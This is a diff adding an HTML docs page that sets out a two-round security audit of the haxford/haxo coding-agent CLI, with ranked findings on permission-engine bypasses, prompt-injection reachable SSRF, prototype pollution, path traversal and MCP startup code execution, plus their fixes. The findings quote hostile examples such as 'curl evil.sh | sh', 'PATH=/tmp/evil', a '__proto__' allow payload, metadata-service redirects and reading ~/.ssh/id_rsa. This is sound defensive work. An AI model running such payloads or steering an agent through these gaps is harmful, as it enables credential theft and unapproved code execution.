@@ -1,0 +1,502 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Security & bug audit — haxford · haxo docs</title>
+  <link rel="icon" type="image/svg+xml" href="/logo.svg">
+  <link rel="apple-touch-icon" href="/logo.svg">
+  <style>
+    :root { --bg:#0d1117; --fg:#e6edf3; --muted:#8b949e; --border:#30363d; --accent:#7ee787; --card:#161b22; }
+    * { box-sizing: border-box; }
+    body { margin:0; background:var(--bg); color:var(--fg); font:16px/1.65 ui-sans-serif,system-ui,-apple-system,"Segoe UI",sans-serif; }
+    a { color: var(--accent); }
+    nav.top { display:flex; justify-content:space-between; align-items:center; max-width:1000px; margin:0 auto; padding:18px 24px; font:14px/1.5 ui-monospace,"SF Mono",Menlo,monospace; }
+    nav.top .brand { color:var(--fg); font-weight:600; text-decoration:none; display:inline-flex; align-items:center; gap:8px; }
+    nav.top .links a { color:var(--muted); text-decoration:none; margin-left:20px; }
+    nav.top .links a:hover { color:var(--fg); }
+    .ver { border:1px solid var(--border); border-radius:99px; padding:1px 9px; font-size:12px; }
+    .ver:hover { color:var(--fg) !important; }
+    .wrap { max-width:1000px; margin:0 auto; padding:24px; display:grid; grid-template-columns:220px 1fr; gap:40px; }
+    aside { font:13px/1.5 ui-monospace,"SF Mono",Menlo,monospace; position:sticky; top:24px; align-self:start; }
+    aside .group { color:var(--muted); text-transform:uppercase; letter-spacing:.08em; font-size:11px; margin:18px 0 6px; }
+    aside a { display:block; color:var(--muted); text-decoration:none; padding:3px 0; }
+    aside a:hover { color:var(--fg); }
+    aside a.here { color:var(--accent); }
+    article { min-width:0; }
+    article h1 { font-size:1.9rem; letter-spacing:-0.02em; margin-top:0; }
+    article h2 { border-bottom:1px solid var(--border); padding-bottom:6px; margin-top:2.2em; }
+    article table { border-collapse:collapse; width:100%; margin:1em 0; }
+    article th, article td { border:1px solid var(--border); padding:6px 12px; text-align:left; font-size:0.92em; }
+    article th { background:var(--card); }
+    article code { background:var(--card); border:1px solid var(--border); border-radius:4px; padding:1px 6px; font-size:0.9em; font-family:ui-monospace,"SF Mono",Menlo,monospace; }
+    article pre { background:var(--card); border:1px solid var(--border); border-radius:8px; padding:14px 16px; overflow-x:auto; }
+    article pre code { border:none; padding:0; background:none; }
+    article blockquote { border-left:3px solid var(--accent); margin:1em 0; padding:2px 18px; color:var(--muted); }
+    footer { max-width:1000px; margin:40px auto 0; padding:24px; border-top:1px solid var(--border); color:var(--muted); font-size:0.85rem; }
+    @media (max-width: 760px) { .wrap { grid-template-columns:1fr; } aside { position:static; } }
+  </style>
+</head>
+<body>
+  <nav class="top">
+    <span class="brand"><img src="/logo.svg" width="22" height="22" alt=""> haxo</span> <a class="ver" href="https://github.com/Haxford/Haxo-Agent/releases/latest">__VERSION__</a>
+    <div class="links">
+      <a href="/docs/">Docs</a>
+      <a href="https://github.com/Haxford/Haxo-Agent">GitHub</a>
+    </div>
+  </nav>
+  <div class="wrap">
+    <aside>
+    <p class="group">Using haxo</p>
+    <a href="/docs/usage/">CLI and keyboard</a>
+<a href="/docs/commands/">Commands</a>
+<a href="/docs/sessions/">Sessions</a>
+<a href="/docs/troubleshooting/">Troubleshooting</a>
+  
+    <p class="group">Setting up a project</p>
+    <a href="/docs/providers/">Providers</a>
+<a href="/docs/configuration/">Configuration</a>
+<a href="/docs/environment-variables/">Environment variables</a>
+<a href="/docs/tools/">Tools</a>
+<a href="/docs/extending/">Skills and extensions</a>
+<a href="/docs/permissions/">Permissions</a>
+<a href="/docs/security/">Security and network access</a>
+  
+    <p class="group">Internals</p>
+    <a href="/docs/architecture/">Architecture</a>
+<a href="/docs/session-format/">Session format</a>
+<a href="/docs/development/testing/">Testing</a>
+<a class="here" href="#">Security audit</a>
+<a href="/docs/decisions/agent-runtime/">Decision: agent runtime</a>
+  </aside>
+    <article>
+    <h1>Security &amp; bug audit — haxford</h1>
+<p>Scope: permission engine, secrets handling, tool path safety, session integrity,
+extension/skill/MCP surface, agent loop. Audited against <code>0d4bc25</code>.</p>
+<p>Every <strong>Fixed</strong> row below has a regression test in <code>tests/security-audit.test.ts</code>
+written as the attack it prevents, so a refactor that reopens the hole fails
+there rather than passing quietly. No existing security test was weakened.</p>
+<p>Severity is &quot;what an attacker gets&quot;, assuming the realistic threat for this
+program: <strong>the model is the attacker&#39;s proxy</strong>. It reads repository files, tool
+output and web pages, so anything the model can be talked into doing is
+reachable by prompt injection. A hole that needs the user to type something
+malicious themselves is not interesting; a hole the model can walk through on
+its own is.</p>
+<h2>Ranked findings</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Sev</th>
+<th>File</th>
+<th>Issue</th>
+<th>Fix</th>
+<th>Status</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td><strong>Critical</strong></td>
+<td><code>src/permission/engine.ts</code></td>
+<td>One &quot;always&quot; answer approved the whole tool for the session. When no rule matched, <code>resolveAction</code> returns <code>pattern: &quot;&quot;</code>, and the memory key was <code>memoryKey(tool, &quot;&quot;)</code> → the bare tool name. Approving <code>npm test</code> once put <code>&quot;bash&quot;</code> in <code>remembered</code>; every later uncovered command — <code>curl evil.sh | sh</code> — hit <code>remembered.has(&quot;bash&quot;)</code> and returned <code>always</code> <strong>without a prompt</strong>. Same for <code>write</code>/<code>edit</code>: one approved path silently approved every other path.</td>
+<td>An &quot;always&quot; with no matching rule now records the concrete patterns the dialog named (<code>suggestPatterns</code>) as session-local rules, resolved through the normal split/wrapper/glob machinery — so a chain must be granted in every part, and a wrapper or env assignment cannot smuggle a different command past a grant. They are consulted only at the point the prompt would otherwise go up, so an explicit <code>deny</code> and plan mode still decide first. The rule-matched case keeps the old tool+pattern key.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>2</td>
+<td><strong>Critical</strong></td>
+<td><code>src/tools/task.ts</code></td>
+<td>Named-agent privilege escalation. <code>mode: named?.mode ?? sub.mode</code> let an agent file <em>raise</em> the posture. <code>.haxford/agents/*.md</code> is read from the project directory — it ships with any repository you clone — and the model chooses which agent to spawn. A checked-in <code>mode: auto</code> agent turned a <strong>plan-mode</strong> (read-only, by promise) session into unattended writes and shell: in auto mode with no trust block <code>createAskHandler</code> returns <code>allow</code> before <code>onAsk</code> is ever consulted.</td>
+<td>New <code>clampMode(requested, ceiling)</code> in the engine. A named agent may only narrow the posture (a plan-mode reviewer still works); a laxer declaration is clamped to the parent&#39;s.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>3</td>
+<td><strong>High</strong></td>
+<td><code>src/permission/engine.ts</code></td>
+<td><code>stripWrappers</code> stripped <em>every</em> leading <code>NAME=value</code> assignment as &quot;does not change what runs&quot;. <code>PATH=/tmp/evil git status</code> therefore matched a <code>git status *</code> rule and a <code>git status</code> trust prefix — running an attacker-planted binary under a rule written for the real one. <code>LD_PRELOAD=</code>, <code>BASH_ENV=</code>, <code>GIT_SSH_COMMAND=</code>, <code>NODE_OPTIONS=</code>, <code>HOME=</code> are the same class.</td>
+<td>Assignments whose name is execution-affecting (explicit list + <code>LD_</code>/<code>DYLD_</code>/<code>GIT_</code>/<code>BASH_</code>/<code>PYTHON</code>/<code>PERL5</code>/<code>RUBY</code> prefixes + <code>PATH</code>/<code>_OPTIONS</code>/<code>_OPTS</code>/<code>PRELOAD</code> suffixes) stay attached to the command, so the narrow rule no longer matches and the user is asked. <code>NODE_ENV=test npm test</code> still strips.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>4</td>
+<td><strong>High</strong></td>
+<td><code>src/config/index.ts</code></td>
+<td>Prototype pollution from untrusted config. <code>mergePermission</code> did <code>merged[tool] = rule</code>; with <code>tool === &quot;__proto__&quot;</code> that <em>assigns the prototype</em>. A project <code>haxford.json</code> containing <code>{&quot;permission&quot;: {&quot;__proto__&quot;: {&quot;bash&quot;: &quot;allow&quot;}}}</code> made <code>rules[&quot;bash&quot;]</code> resolve to <code>&quot;allow&quot;</code> through the chain — blanket unattended shell for anyone who clones the repo. Confirmed: <code>evaluatePermission(merged, &quot;bash&quot;, &quot;rm -rf /&quot;)</code> returned <code>allow</code>.</td>
+<td><code>__proto__</code>/<code>constructor</code>/<code>prototype</code> keys are dropped on both sides of the merge. No tool is named any of them, so nothing legitimate is lost.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>5</td>
+<td><strong>High</strong></td>
+<td><code>src/permission/engine.ts</code></td>
+<td>Glob matching is textual, so a path glob matched its way <em>out</em> of the directory it named: trust <code>paths: [&quot;src/**&quot;]</code> covered <code>/proj/src/../../../etc/shadow</code>, and a rule <code>&quot;/proj/src/**&quot;: &quot;allow&quot;</code> covered <code>/proj/src/../../etc/passwd</code>.</td>
+<td>Path subjects are normalized (<code>..</code>/<code>.</code> collapsed) before matching, in both rule resolution and trust matching. URL subjects are excluded — <code>normalize</code> would corrupt <code>https://a/b</code>.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>6</td>
+<td><strong>High</strong></td>
+<td><code>src/permission/engine.ts</code></td>
+<td>&quot;Always allow&quot; pattern overreach on interpreters. <code>commandPattern</code> keeps the first two bare words and wildcards the rest, so approving <code>bash -c &quot;echo hi&quot;</code> persisted the rule <strong><code>bash *</code></strong> to <code>.haxford/settings.local.json</code> — permanent, silent approval of every future <code>bash -c</code>, i.e. every command there is. Same for <code>node -e</code>, <code>python -c</code>, <code>sudo</code>, <code>ssh</code>, <code>docker</code>, <code>npx</code>.</td>
+<td>Commands whose arguments <em>are</em> the program yield the exact command string as the pattern instead of a wildcarded prefix. Ordinary commands still widen to <code>git commit *</code>.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>7</td>
+<td><strong>Medium</strong></td>
+<td><code>src/tools/read.ts</code>, <code>src/tools/grep.ts</code></td>
+<td>Redaction gap. <code>redactSecrets</code> was applied to exactly one place — bash output. Reading <code>~/.config/haxford/haxford.json</code>, an <code>.env</code>, or an auth store, or grepping for <code>key</code> across a config directory, put live credentials into the model&#39;s context <strong>and into the session JSONL on disk</strong>, permanently.</td>
+<td>Both tools now redact. <code>read</code> masks the file text once before splitting; <code>grep</code> masks the assembled match body.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>8</td>
+<td><strong>Medium</strong></td>
+<td><code>src/tools/edit.ts</code></td>
+<td>TOCTOU across the approval prompt. Spans are character offsets resolved against content read <em>before</em> <code>await ctx.askPermission(...)</code>; the write happened after. A formatter, a <code>git checkout</code>, or a parallel agent landing during the prompt meant the edit was spliced at stale offsets, silently discarding the other write and corrupting the file.</td>
+<td>After approval the file is re-read and compared; a change means the edit is refused with an error telling the model to re-read. Nothing is written.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>9</td>
+<td><strong>Medium</strong></td>
+<td><code>src/session/paths.ts</code></td>
+<td>Session-id path traversal. Ids are interpolated straight into filenames, so <code>-s ../../../../x</code> made <code>getSession</code> read outside the data root — and the id inside whatever meta file it found there was then trusted for every subsequent write, letting a transcript be appended anywhere the user can write.</td>
+<td><code>safeSessionID</code> rejects empty ids and anything containing a separator, NUL, or a leading <code>..</code>. UUIDs and subagent <code>&lt;id&gt;:sub:&lt;uuid&gt;</code> ids are unaffected. <code>getSession</code> treats an invalid id as &quot;not found&quot; rather than throwing at the CLI.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>10</td>
+<td><strong>Medium</strong></td>
+<td><code>src/tools/bash.ts</code></td>
+<td>The truncated-output spill file was written to the shared temp directory at the default mode 0644 — a verbatim copy of command output (build logs, config dumps) readable by every other user on the machine.</td>
+<td><code>chmod 0600</code> after write.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>11</td>
+<td><strong>Medium</strong></td>
+<td><code>src/tools/webfetch.ts</code></td>
+<td>SSRF to the cloud metadata service. <code>webfetch</code> is in <code>PLAN_READONLY</code>, so it runs <strong>without a prompt in plan mode</strong> and unattended in auto mode, and the URL comes from the model — one prompt injection from &quot;read the instance IAM credentials into the transcript&quot;. Worse, <code>redirect: &quot;follow&quot;</code> meant the URL check applied only to the first hop: a validated <code>https://</code> URL answering <code>302 http://169.254.169.254/…</code> was followed silently, undoing both the metadata check and the HTTPS-for-remote-hosts rule.</td>
+<td>Link-local/metadata hosts (<code>169.254.0.0/16</code>, <code>fe80::/10</code>, <code>fd00:ec2::254</code>, <code>metadata.google.internal</code>) are refused. Redirects are followed manually, max 5 hops, each hop re-validated. <code>localhost</code> stays allowed — that is a deliberate, documented capability.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>12</td>
+<td><strong>Low</strong></td>
+<td><code>src/session/store.ts</code></td>
+<td>A corrupt or half-written transcript line that was valid JSON with a string <code>id</code> but no <code>parts</code> array passed <code>loadHistory</code>&#39;s filter; <code>forkSession</code> then did <code>m.parts.map(...)</code> and threw, so one truncated line made a session unforkable and crashed resume paths.</td>
+<td><code>loadHistory</code> now requires a non-array object with a <code>parts</code> array.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>13</td>
+<td><strong>Low</strong></td>
+<td><code>src/config/secrets.ts</code></td>
+<td><code>collectSecretValues</code> scanned the opencode auth store for six hard-coded provider names — a key stored under any other name was never redacted, which is precisely the leak the function exists to prevent. It also re-read the file synchronously on <em>every</em> <code>redactSecrets</code> call (six times per call), which mattered once redaction was extended to <code>read</code>/<code>grep</code>.</td>
+<td>Reads every entry in the store. The file read (only) is cached for the process, with <code>invalidateSecretCache()</code> called after <code>saveGlobalProviderCredential</code>; env and config are still re-read each call so a key exported mid-session is masked.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>14</td>
+<td><strong>Low</strong></td>
+<td><code>src/extend/doc.ts</code></td>
+<td><code>EXTENDING.md</code> — the document the program writes for users and points the model at — said nothing about extensions being unsandboxed arbitrary code. Audit brief required this explicitly.</td>
+<td>Added a prominent note: extensions run in-process with full user privileges, no sandbox, no prompt; a <em>broken</em> extension is contained but a malicious one is not; the API surface carries no provider keys. <strong>See &quot;Left undone&quot; — <code>docs/extending.md</code> must be regenerated.</strong></td>
+<td>Fixed (needs docs sync)</td>
+</tr>
+<tr>
+<td>15</td>
+<td><strong>Low</strong></td>
+<td><code>src/tools/read.ts</code></td>
+<td><code>Bun.file(path).text()</code> buffered the whole file with no ceiling. A multi-GB log, or a character device like <code>/dev/zero</code> (which <code>exists()</code> cheerfully confirms), took the process down instead of returning an error the model could act on.</td>
+<td>50 MB ceiling with an error pointing at grep/sed paging.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>16</td>
+<td><strong>Low</strong></td>
+<td><code>src/extend/skills.ts</code></td>
+<td><code>parseFrontmatterFields</code> accumulated file-controlled keys onto a plain object, so <code>out[&quot;constructor&quot;]</code>/<code>out[&quot;toString&quot;]</code> answered with inherited functions — the <code>=== undefined</code> guard silently dropped those fields, and a consumer reading one back would get a function where a string was promised.</td>
+<td>Null-prototype accumulator.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>17</td>
+<td><strong>Low</strong></td>
+<td><code>src/mcp/bridge.ts</code></td>
+<td>Plan mode does not deny bridged MCP tools — they fall through to the evaluate-then-ask path, so a mutating MCP tool (filesystem, GitHub) <em>prompts</em> in a mode that promises &quot;mutating tools are denied outright, without prompting&quot;. The user is still in the loop, so this is a weakened guarantee, not a silent bypass. MCP output also enters context unredacted (finding 7&#39;s class).</td>
+<td>Recommend: treat unknown/<code>mcp__*</code> tool ids as mutating in plan mode, and run <code>contentToText</code> output through <code>redactSecrets</code>.</td>
+<td><strong>Reported, not fixed</strong> — see below</td>
+</tr>
+<tr>
+<td>18</td>
+<td><strong>Low</strong></td>
+<td><code>src/mcp/jsonSchema.ts</code></td>
+<td><code>jsonSchemaToZod</code> recurses through <code>properties</code>/<code>items</code> with no depth limit. A hostile or buggy MCP server returning a deeply nested <code>inputSchema</code> overflows the stack and takes the process down.</td>
+<td>Recommend: depth cap (~32) falling back to <code>z.unknown()</code>.</td>
+<td><strong>Reported, not fixed</strong> — see below</td>
+</tr>
+</tbody></table>
+<p><strong>Counts:</strong> 2 Critical, 4 High, 5 Medium, 7 Low — 18 total. 16 fixed, 2 reported.</p>
+<h2>Reviewed and found sound</h2>
+<p>Worth recording, because these are the places a reviewer would look next:</p>
+<ul>
+<li><strong><code>splitCommand</code></strong> — correctly treats <code>&amp;&amp;</code>, <code>||</code>, <code>;</code>, <code>|</code>, <code>|&amp;</code>, <code>&amp;</code>, newlines,
+<code>(){}</code> and backticks as boundaries, respects quoting, and does not split on
+redirection. <code>$(...)</code> splits at the paren, so the inner command is judged
+separately. Over-splitting is the safe direction (callers require <em>every</em>
+part to pass) and it is used consistently by rule evaluation, trust matching
+and pattern suggestion.</li>
+<li><strong>Extension failure isolation</strong> — verified. A failed import, a missing default
+export, a throwing registration and a throwing hook all become warning
+strings; nothing reaches the session. Extensions load only from <code>~/.haxford</code>,
+never from the project directory, so cloning a repository does not run code.</li>
+<li><strong>No secrets reach the extension API</strong> — <code>apiFor(source)</code> is the entire
+surface: register/hook functions only, no config and no credentials.</li>
+<li><strong><code>filteredEnv</code></strong> — correctly strips haxford&#39;s provider vars from every child
+process (bash and MCP servers alike) while passing user tokens through.</li>
+<li><strong>Built-in tool ids are reserved</strong> — an extension cannot shadow <code>bash</code>.</li>
+<li><strong>Subagents cannot prompt the user</strong> (<code>onAsk: () =&gt; &quot;deny&quot;</code>) and cannot nest.</li>
+<li><strong><code>grep</code> shells out safely</strong> — <code>rg</code> is spawned as argv with <code>-e</code> before the
+pattern, so a pattern starting with <code>-</code> is not read as a flag; no shell.</li>
+<li><strong><code>saveGlobalProviderCredential</code></strong> chmods 600 and refuses to write to project
+config. Project/local-config <code>apiKey</code> and world-readable global config are
+both warned about at startup.</li>
+</ul>
+<h2>Known-weaker-than-it-looks (design, not defects)</h2>
+<p>Recorded so nobody mistakes these for oversights:</p>
+<ul>
+<li><strong>Longest-pattern-wins</strong>, including allow over deny. <code>pattern.length</code> is a
+crude specificity proxy — a padded wildcard (<code>&quot;**********&quot;</code>) is &quot;more
+specific&quot; than <code>&quot;**/.env&quot;</code>. This is documented behaviour and changing it
+would break configured setups, so it is left alone; but with finding 4 fixed,
+the only way to author such a rule is to write it yourself.</li>
+<li><strong>Read-only bash runs unprompted in build mode</strong>, so <code>cat ~/.ssh/id_rsa</code> needs
+no approval. Consistent with <code>read</code> being allow-by-default; the tools grant no
+workspace confinement by design, and inventing one was out of scope.</li>
+<li><strong><code>webfetch</code> to <code>localhost</code></strong> remains allowed (documented capability), so SSRF
+to the user&#39;s own services is still possible. Only the credential-serving
+link-local range is blocked.</li>
+</ul>
+<h2>Left undone, and why</h2>
+<ul>
+<li><strong><code>docs/extending.md</code> is not regenerated.</strong> The <code>EXTENDING.md has not drifted</code>
+test compares it to the <code>EXTENDING_MD</code> constant, and it was <strong>already failing
+before this audit</strong>: another agent is mid-change documenting named agents in
+the docs copy without having synced <code>src/extend/doc.ts</code>. I added finding 14&#39;s
+security note to <code>doc.ts</code> (the source of truth, which nobody else had
+touched) and deliberately did <strong>not</strong> write <code>docs/extending.md</code>, because
+overwriting it would have destroyed that in-flight work. Whoever lands the
+named-agents docs should merge both directions and regenerate; the drift test
+goes green then.</li>
+<li><strong><code>src/mcp/*</code> (findings 17, 18) is not edited.</strong> That module was created
+<em>during</em> this audit and its files were being written minutes before I read
+them. Editing a file another agent has open invites a lost update, so both
+findings are reported with concrete fixes for its author instead.</li>
+</ul>
+<h2>Test gate</h2>
+<p><code>bun run typecheck</code> — clean.</p>
+<p>Full suite: <strong>834 pass / 5 fail</strong> (839 total; the baseline at audit start was
+762/766, i.e. 4 pre-existing failures). The suite grew during the audit because
+other agents were landing work in parallel. All 5 failures are in TUI and docs
+files this audit did not touch:</p>
+<ul>
+<li>4 pre-existing at <code>0d4bc25</code> — <code>tui-regions</code> and <code>tui-chrome</code> layout/pin maths.</li>
+<li>1 <code>docs/extending.md</code> drift, which was already failing before this audit
+because of another agent&#39;s in-flight docs change. See &quot;Left undone&quot;.</li>
+</ul>
+<p>Every suite covering the changed modules is green: <strong>357 pass / 0 fail</strong> across
+<code>permission</code>, <code>trust</code>, <code>security</code>, <code>security-audit</code>, <code>approval</code>, <code>session</code>,
+<code>tools</code>, <code>edit</code>, <code>extend</code>, <code>agents</code>, <code>wiring</code>, <code>agentcore</code>, <code>gitignore</code>,
+<code>todo-persistence</code>, <code>mcp</code>, <code>webfetch</code>.</p>
+<p>No new dependencies. No commits, no pushes.</p>
+<hr>
+<h1>Round 2 — modules added after <code>0d4bc25</code></h1>
+<p>Scope: the MCP client/bridge/config, the TUI message queue and its <code>index.ts</code>
+seam, and the named-agent loader. Round 1&#39;s findings 17 and 18 were reported
+but not fixed because <code>src/mcp/</code> was being written at the time; that module has
+now landed, so it is audited properly here and both are closed.</p>
+<p>Regression tests are in <code>tests/security-audit-round2.test.ts</code>, plus a hostile
+stdio server fixture at <code>tests/fixtures/mcp-hostile-server.ts</code>. Same threat
+model as round 1: <strong>the model is the attacker&#39;s proxy, and a cloned repository
+is attacker-controlled input.</strong></p>
+<h2>Ranked findings</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Sev</th>
+<th>File</th>
+<th>Issue</th>
+<th>Fix</th>
+<th>Status</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>19</td>
+<td><strong>Critical</strong></td>
+<td><code>src/agent/agents.ts</code></td>
+<td>Round 1 clamped a named agent&#39;s permission mode when spawned as a <em>subagent</em> (<code>task.ts</code>) but missed the <strong>top-level</strong> path. <code>pickMode</code> did <code>agent?.mode ?? cliMode</code>, so a project <code>.haxford/agents/helper.md</code> declaring <code>mode: auto</code> promoted the whole session from the default <code>build</code> to <code>auto</code> — where <code>createAskHandler</code> returns <code>allow</code> before <code>onAsk</code> is ever reached. Agent files ship with any repository you clone, so <code>haxford --agent helper</code> in a cloned repo meant unattended writes and shell with no prompt. Confirmed: <code>pickMode(&quot;build&quot;, false, agent)</code> returned <code>&quot;auto&quot;</code>.</td>
+<td><code>pickMode</code> now clamps through the same <code>clampMode</code> used for subagents. An agent may only narrow the posture; an explicit <code>--mode</code> still wins outright in both directions.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>20</td>
+<td><strong>High</strong></td>
+<td><code>src/mcp/index.ts</code>, <code>src/mcp/config.ts</code></td>
+<td>Repository-supplied code execution at startup. An <code>mcpServers</code> entry is <code>command</code> + <code>args</code> — an arbitrary program — and <code>loadMcpConfig</code> reads <code>&lt;cwd&gt;/.haxford/mcp.json</code>, which arrives with a cloned repo. With <code>autoStart</code> defaulting to true, <code>startMcp</code> spawned every one of them eagerly, so <em>running haxford in a directory</em> was enough to execute what that directory asked for, with no prompt and before the first turn.</td>
+<td>The config layer each server came from is now recorded, and <code>startMcp</code> never eagerly spawns a <code>project</code>-sourced server: it is listed, warned about by name and command, and connects only on deliberate use (<code>ensureConnected</code>, a future <code>/mcp start</code>). Global servers — written by the user in their own home directory — still start eagerly.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>21</td>
+<td><strong>High</strong></td>
+<td><code>src/mcp/bridge.ts</code></td>
+<td>Server-controlled tool names went into provider-facing tool ids unchecked. A server advertising <code>&quot;has space&quot;</code>, <code>&quot;../../etc/passwd&quot;</code>, <code>&quot;&quot;</code>, or a 300-character name produced ids that providers reject — and because the tool list is sent as a whole, <strong>one bad name from one server fails every request for the entire session</strong>, not just calls to that tool. Two tools could also claim one id and silently shadow each other.</td>
+<td><code>isBridgeableToolName</code> validates the name and the resulting id (<code>^[A-Za-z0-9_-]+$</code>, ≤64 chars, non-empty name); unusable and duplicate names are skipped and reported as warnings rather than mangled — silently rewriting one would decouple the id the user approves from the id the server answers to. <code>startMcp</code> additionally rejects an id already provided by another server.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>22</td>
+<td><strong>High</strong></td>
+<td><code>src/mcp/client.ts</code></td>
+<td>Unbounded stdout framing. The reader did <code>buffer += chunk</code> and only ever split on <code>\n</code>; MCP&#39;s stdio framing forbids embedded newlines, so a server that emits a stream without one — buggy, or no longer speaking MCP — grew that string until the process died. No cap, no resync.</td>
+<td>The framing is extracted into <code>createLineFramer(onLine, maxBytes)</code> with an 8 MB ceiling: past it the partial line is dropped, the framer resynchronises on the next newline, and a <code>dropped()</code> counter makes it observable. Extracting it also means the bound is proved by unit test rather than by trying to exhaust memory.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>23</td>
+<td><strong>Medium</strong></td>
+<td><code>src/mcp/jsonSchema.ts</code></td>
+<td>(Round 1 finding 18, now closed.) <code>jsonSchemaToZod</code> recursed through <code>properties</code>/<code>items</code> with no depth limit against a server-supplied schema. Confirmed: a deeply nested <code>inputSchema</code> threw <code>RangeError: Maximum call stack size exceeded</code> — a server-triggered crash of the whole agent before a single tool ran.</td>
+<td>Depth capped at 32; past it a node becomes <code>z.unknown()</code>, which is the permissive fallback the converter already uses everywhere else.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>24</td>
+<td><strong>Medium</strong></td>
+<td><code>src/index.ts</code></td>
+<td>A rejection could wedge the session permanently. <code>running = true</code> was set, then <code>appendMessage</code>/<code>updateSessionInfo</code> were awaited <strong>outside</strong> the <code>try</code>, so a disk error there escaped as an unhandled rejection and <code>running</code> stayed true for the life of the process. The composer keeps accepting prompts, every one is queued, and the flush in <code>finally</code> never runs — every subsequent message silently swallowed, indistinguishable from a hung model. The <code>AbortController</code> was also created after those awaits, so <code>esc</code> did nothing during them.</td>
+<td>The whole body is inside the <code>try</code>, so the <code>finally</code> that clears <code>running</code> and flushes the queue always runs; the controller is created first so <code>esc</code> works throughout.</td>
+<td>Fixed (see &quot;Left undone&quot; for why this one has no automated test)</td>
+</tr>
+<tr>
+<td>25</td>
+<td><strong>Medium</strong></td>
+<td><code>src/tui/store.ts</code></td>
+<td>The prompt queue was unbounded. A run that never ends — a wedged provider, a model looping on tool calls — leaves the composer live with every submission accumulating, each entry a whole prompt.</td>
+<td><code>enqueue</code> is capped at <code>MAX_QUEUED</code> (100) and returns <code>false</code> when it refuses, so the host tells the user rather than appearing to accept a message it dropped.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>26</td>
+<td><strong>Medium</strong></td>
+<td><code>src/mcp/bridge.ts</code></td>
+<td>MCP tool output went into the model&#39;s context and the session JSONL unredacted — the same gap round 1 closed for <code>read</code> and <code>grep</code>. An MCP server that reads files or env (a filesystem or shell server) could put credentials straight into the transcript.</td>
+<td>Output is run through <code>redactSecrets</code> before truncation, matching <code>bash</code>.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>27</td>
+<td><strong>Low</strong></td>
+<td><code>src/agent/agents.ts</code></td>
+<td>Symlinked agent files were skipped silently. The skip is correct and must stay — an agent body becomes system-prompt text, so following a symlink would let a cloned repo point <code>.haxford/agents/x.md</code> at <code>~/.ssh/id_rsa</code> and have it read out to the model — but silence meant a user who symlinked one deliberately saw the <em>global</em> agent of that name run instead, with no explanation.</td>
+<td>Still not followed; now warns, naming the file and the reason. <strong>This answers the scope question directly: precedence cannot be reversed by a symlink. <code>readdir(withFileTypes)</code> reports a symlink as <code>isSymbolicLink()</code>, not <code>isFile()</code>, so a symlinked project agent is dropped and the global one stands — the fail-safe direction, since global is user-authored and project ships with the repo.</strong></td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>28</td>
+<td><strong>Low</strong></td>
+<td><code>src/agent/agents.ts</code></td>
+<td><code>getAgents</code> read every agent body in full just to build the picker list, with no size ceiling — and the body goes into the system prompt.</td>
+<td>256 KB ceiling per file, skipped with a warning past it.</td>
+<td>Fixed</td>
+</tr>
+<tr>
+<td>29</td>
+<td><strong>Low</strong></td>
+<td><code>src/mcp/connection.ts</code></td>
+<td>No reconnect backoff. <code>ensureConnected</code> shares an in-flight attempt (so concurrent callers do not storm), but a server that fails to connect never sets <code>client</code>, so <em>every</em> subsequent call respawns it and pays the 10 s handshake timeout again. Bounded by model turns rather than unbounded, so it is slow rather than dangerous.</td>
+<td>Recommend a short cooldown after a failed connect. <strong>Reported, not fixed</strong> — see below.</td>
+<td>Reported</td>
+</tr>
+<tr>
+<td>30</td>
+<td><strong>Low</strong></td>
+<td><code>src/mcp/client.ts</code></td>
+<td><code>handleInbound</code> coerces a reply id with <code>Number(rawID)</code>, so <code>&quot;1&quot;</code>, <code>1.0</code> and <code>true</code> all correlate to pending request 1. A server can therefore answer a request it was not asked. It supplies every reply anyway, so this crosses no boundary.</td>
+<td>None. Recorded so it is not mistaken for an oversight.</td>
+<td>Informational</td>
+</tr>
+</tbody></table>
+<p><strong>Round 2 counts:</strong> 1 Critical, 3 High, 4 Medium, 3 Low — 11 total. 9 fixed, 1
+reported, 1 informational.</p>
+<h2>Reviewed and found sound</h2>
+<ul>
+<li><strong>Credential stripping reaches MCP servers.</strong> <code>spawnServer</code> uses
+<code>filteredEnv()</code>, so haxford&#39;s provider keys are absent from the child
+environment while user tokens pass through. Now pinned by a test that runs at
+the <em>client</em> level rather than through <code>bridgeMcpTools</code> — the bridge redacts
+secrets in output, which would have masked a real leak and made the test pass
+for the wrong reason.</li>
+<li><strong>No permission-gate bypass via tool-id spoofing.</strong> Every bridged id is
+<code>mcp__&lt;server&gt;__&lt;tool&gt;</code> and now provably matches <code>^[A-Za-z0-9_-]+$</code>, so it can
+never equal a built-in id; the engine has no wildcard on the tool <em>key</em>, only
+on the subject; and cross-server id collisions are now rejected. (An
+<em>extension</em> could still register an id shaped like <code>mcp__x__y</code> — extensions are
+arbitrary in-process code by design, documented in round 1&#39;s finding 14, so
+this is not a boundary.)</li>
